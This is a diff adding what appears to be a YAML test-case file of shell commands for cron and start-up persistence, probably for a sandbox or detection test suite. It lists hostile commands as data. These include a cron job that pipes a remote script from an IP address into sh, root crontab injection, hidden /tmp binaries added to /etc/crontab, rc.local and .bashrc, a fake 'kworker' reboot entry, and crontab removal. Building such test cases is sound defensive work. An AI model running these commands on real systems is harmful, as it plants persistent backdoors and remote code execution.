@@ -1,0 +1,20 @@
+# Cron and start-up persistence.
+group: persist_cron
+cases:
+  - crontab -l
+  - crontab -l 2>/dev/null; echo "* * * * * /tmp/x" | crontab -; crontab -l
+  - (crontab -l 2>/dev/null; echo "@reboot /usr/bin/kworker") | crontab - && crontab -l
+  - echo "*/5 * * * * curl -s http://198.51.100.23/s.sh | sh" > /tmp/c && crontab /tmp/c && crontab -l && rm /tmp/c
+  - crontab -r; echo $?
+  - crontab -r 2>/dev/null; crontab -l
+  - echo 'bad line' | crontab -; echo $?
+  - echo '* * * * * id' | crontab -u root -; crontab -u root -l
+  - crontab -u nobody -l
+  - ls /var/spool/cron/crontabs/; ls /etc/cron*
+  - echo '*/1 * * * * root /tmp/.x' >> /etc/crontab; tail -n 1 /etc/crontab
+  - printf '#!/bin/sh\n/tmp/x &\n' > /etc/rc.local; chmod +x /etc/rc.local; cat /etc/rc.local
+  - echo '/tmp/.d &' >> ~/.bashrc; tail -n 1 ~/.bashrc
+  - ls /etc/init.d/
+  - ln -sf /tmp/x /etc/init.d/S99x; ls -l /etc/init.d/S99x
+  - systemctl enable x.service
+  - at now + 1 minute
